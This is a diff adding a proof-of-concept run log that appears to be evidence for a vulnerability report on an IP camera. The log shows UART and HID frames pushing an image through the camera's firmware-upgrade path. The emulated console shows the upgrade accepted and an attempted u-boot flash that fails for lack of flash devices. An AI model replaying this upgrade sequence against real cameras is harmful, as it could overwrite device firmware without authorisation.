@@ -1,0 +1,32 @@
+# Host side: ks_poc.py transcript (emulation_evidence/poc_run/poc.log). QEMU chardev sockets stand in for the
+# camera control UART (/dev/ttyS3) and HID gadget (/dev/hidg0). ">>" = sent to the camera, "<<" = camera reply.
+# Middle of long hex lines removed ("..."); every frame is 64 bytes with a 1-byte additive checksum.
+[uart] >> aa bb cc 20 06 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 0 ... 0 00 00 00 00 00 00 00 00 00 00 00 57 GetSoftVer
+[poc] GetSoftVer reply: aa bb cc 20 07 14 00 56 31 30 30 2d 32 30 32 34 30 ...  00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 6e
+[uart] >> aa bb cc 22 00 04 00 00 00 09 f6 00 00 00 00 00 00 00 00 00 00 0 ...  UpgradeGetFileSize size=2550 (image 2404 bytes)
+[poc] GetFileSize reply: aa bb cc 22 01 01 00 00 00 00 00 00 00 00 00 00 0 ...  00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 55
+[hid] >> bb 00 4f 50 53 45 64 00 00 00 4b 55 31 39 30 38 ... (513 bytes) HID report 1/5 (BB 00 + 510 image bytes)
+[hid] >> bb 00 42 30 38 2d 31 37 20 50 4f 43 20 2a 55 4e ... (513 bytes) HID report 5/5 (BB 00 + 364 image bytes)
+[poc] done (phase data)
+[uart] >> aa bb cc 22 02 01 00 44 00 00 00 00 00 00 00 00 00 00 00 00 00 0 ... e (transport checksum 0x44) -> DEVManagerUpgrade
+[poc] FileComplete reply: aa bb cc 22 03 01 00 00 00 00 00 00 00 00 00 00  ...  00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 57
+[poc] done (phase complete)
+
+# Camera side: /customer/ipcamera stdout on the serial console (emulation_evidence/poc_run/console.log lines 232-247)
+recv buf_size=2550
+->start to update!
+DEVManagerUpgrade ret=0
+head.hardware[6] = 0
+
+Could not open mtd device: /dev/mtd5
+Can't open device for writing!
+codeccfg.version=279
+Open file failed.Could not open mtd device: /dev/mtd5
+Can't open device for writing!
+KSDeviceWrite mEptzFacSaveConfig error!
+img part name u-boot
+upgrade start
+img:2304 u-boot
+Could not open mtd device: /dev/mtd0
+Can't open device for writing!
+   upgrade failed
